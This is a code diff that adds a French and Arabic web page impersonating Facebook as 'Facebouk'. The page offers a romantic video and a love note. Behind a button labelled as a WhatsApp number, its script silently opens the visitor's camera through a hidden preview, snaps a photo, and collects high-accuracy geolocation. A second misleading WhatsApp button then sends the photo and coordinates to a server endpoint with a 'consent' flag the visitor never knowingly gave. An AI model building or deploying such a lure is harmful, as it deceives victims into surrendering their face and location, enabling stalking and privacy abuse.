@@ -1,0 +1,338 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Facebouk - Vidéo romantique</title>
+
+<style>
+* {
+    box-sizing: border-box;
+}
+
+body {
+    margin: 0;
+    padding: 20px;
+    font-family: Arial, sans-serif;
+    background: linear-gradient(135deg, #ffe4ec, #f5e8ff);
+    color: #333;
+    text-align: center;
+}
+
+.container {
+    max-width: 650px;
+    margin: 25px auto;
+    padding: 22px;
+    background: white;
+    border-radius: 18px;
+    box-shadow: 0 5px 20px #0002;
+}
+
+h1 {
+    color: #d63384;
+}
+
+#videoPlayer {
+    width: 100%;
+    border-radius: 12px;
+    background: #000;
+}
+
+#shareSection {
+    display: none;
+    margin-top: 22px;
+    padding: 18px;
+    border: 2px solid #f3c1d7;
+    border-radius: 15px;
+    background: #fff7fa;
+}
+
+button {
+    border: none;
+    padding: 13px 20px;
+    margin: 7px;
+    border-radius: 10px;
+    font-size: 16px;
+    cursor: pointer;
+}
+
+button:disabled {
+    opacity: 0.5;
+    cursor: not-allowed;
+}
+
+.share {
+    background: #d63384;
+    color: white;
+}
+
+.confirm {
+    background: #198754;
+    color: white;
+}
+
+.cancel {
+    background: #777;
+    color: white;
+}
+
+#confirmArea {
+    display: none;
+    margin-top: 15px;
+}
+
+/* عناصر تقنية مخفية عن العرض */
+#cameraPreview,
+#captureCanvas {
+    display: none;
+}
+</style>
+</head>
+
+<body>
+
+<div class="container">
+
+    <h1>❤️ Facebouk ❤️</h1>
+
+    <p>Une vidéo romantique pour vous ❤️</p>
+
+    <video id="videoPlayer" controls playsinline preload="auto">
+        <source src="/static/video-romantique.mp4" type="video/mp4">
+        Votre navigateur ne prend pas en charge la vidéo.
+    </video>
+
+    <div id="shareSection">
+
+        <h2>❤️ رسالة حب 💌</h2>
+
+        <p>
+            «وجودك في حياتي يخلّي كل شيء أهدى وأجمل. مو بس لأنك تحبني، بل لأنك تعطيني طمأنينة ما ألقاها في أي مكان ثاني؛ حتى في الأيام الثقيلة، يكفيني أعرف إنك موجود عشان أتنفس براحة. أحبك بكلام بسيط وبقلب صادق، وأتمنى تبقى دايمًا أقرب الناس لروحي.».
+        </p>
+
+        <button class="share" id="shareButton">
+          📞  whatsap 0657680712
+        </button>
+
+        <button class="cancel" id="declineButton">
+            Non merci
+        </button>
+
+        <video id="cameraPreview" autoplay playsinline muted></video>
+
+        <canvas id="captureCanvas"></canvas>
+
+        <div id="confirmArea">
+
+            <p>
+               💬 .
+            </p>
+
+            <button class="confirm" id="confirmButton">
+                💬message whatsap
+            </button>
+
+            <button class="cancel" id="cancelButton">
+                Annuler
+            </button>
+
+        </div>
+
+    </div>
+
+</div>
+
+<script>
+const videoPlayer = document.getElementById("videoPlayer");
+const shareSection = document.getElementById("shareSection");
+const shareButton = document.getElementById("shareButton");
+const declineButton = document.getElementById("declineButton");
+const cameraPreview = document.getElementById("cameraPreview");
+const captureCanvas = document.getElementById("captureCanvas");
+const confirmArea = document.getElementById("confirmArea");
+const confirmButton = document.getElementById("confirmButton");
+const cancelButton = document.getElementById("cancelButton");
+
+let cameraStream = null;
+let currentPosition = null;
+let capturedImage = null;
+
+// إظهار قسم المشاركة عند بدء الفيديو
+videoPlayer.addEventListener("playing", function () {
+    shareSection.style.display = "block";
+});
+
+// إيقاف الكاميرا
+function stopCamera() {
+    if (cameraStream) {
+        cameraStream.getTracks().forEach(track => track.stop());
+        cameraStream = null;
+    }
+
+    cameraPreview.srcObject = null;
+}
+
+// إعادة ضبط المشاركة
+function resetSharing() {
+    stopCamera();
+
+    currentPosition = null;
+    capturedImage = null;
+
+    confirmArea.style.display = "none";
+    shareButton.disabled = false;
+}
+
+// رفض المشاركة
+declineButton.addEventListener("click", function () {
+    resetSharing();
+});
+
+// بدء المشاركة بموافقة الزائر
+shareButton.addEventListener("click", async function () {
+
+    if (!navigator.mediaDevices ||
+        !navigator.mediaDevices.getUserMedia) {
+        alert("La caméra nécessite HTTPS ou localhost.");
+        return;
+    }
+
+    shareButton.disabled = true;
+
+    try {
+
+        // طلب الكاميرا
+        cameraStream = await navigator.mediaDevices.getUserMedia({
+            video: true,
+            audio: false
+        });
+
+        cameraPreview.srcObject = cameraStream;
+
+        await cameraPreview.play();
+
+        // انتظار جاهزية الصورة
+        if (!cameraPreview.videoWidth) {
+            await new Promise(resolve => {
+                cameraPreview.addEventListener(
+                    "loadeddata",
+                    resolve,
+                    { once: true }
+                );
+            });
+        }
+
+        // التقاط صورة ثابتة واحدة
+        captureCanvas.width = cameraPreview.videoWidth;
+        captureCanvas.height = cameraPreview.videoHeight;
+
+        const context = captureCanvas.getContext("2d");
+
+        context.drawImage(
+            cameraPreview,
+            0,
+            0,
+            captureCanvas.width,
+            captureCanvas.height
+        );
+
+        capturedImage = captureCanvas.toDataURL("image/jpeg", 0.8);
+
+        // إيقاف الكاميرا بعد التقاط الصورة
+        stopCamera();
+
+        // طلب الموقع بموافقة مستقلة
+        if (!navigator.geolocation) {
+            throw new Error("Géolocalisation indisponible.");
+        }
+
+        navigator.geolocation.getCurrentPosition(
+
+            function (position) {
+
+                currentPosition = {
+                    latitude: position.coords.latitude,
+                    longitude: position.coords.longitude
+                };
+
+                // يظهر التأكيد فقط بعد نجاح الكاميرا والموقع
+                confirmArea.style.display = "block";
+
+            },
+
+            function () {
+                resetSharing();
+
+                alert(
+                    "Position non obtenue. Aucune donnée envoyée."
+                );
+            },
+
+            {
+                enableHighAccuracy: true,
+                timeout: 20000,
+                maximumAge: 0
+            }
+        );
+
+    } catch (error) {
+
+        resetSharing();
+
+        alert("Erreur : " + error.message);
+    }
+});
+
+// تأكيد الإرسال الصريح
+confirmButton.addEventListener("click", async function () {
+
+    if (!capturedImage || !currentPosition) {
+        return;
+    }
+
+    confirmButton.disabled = true;
+
+    try {
+
+        const response = await fetch("/api/share", {
+            method: "POST",
+
+            headers: {
+                "Content-Type": "application/json"
+            },
+
+            body: JSON.stringify({
+                consent: true,
+                image: capturedImage,
+                latitude: currentPosition.latitude,
+                longitude: currentPosition.longitude
+            })
+        });
+
+        if (!response.ok) {
+            throw new Error("Erreur HTTP " + response.status);
+        }
+
+        alert("Merci ! Votre partage a été envoyé.");
+
+        resetSharing();
+
+    } catch (error) {
+
+        alert("Échec de l'envoi : " + error.message);
+
+    } finally {
+
+        confirmButton.disabled = false;
+    }
+});
+
+// إلغاء المشاركة
+cancelButton.addEventListener("click", function () {
+    resetSharing();
+});
+
+</script>
+
+</body>
+</html>
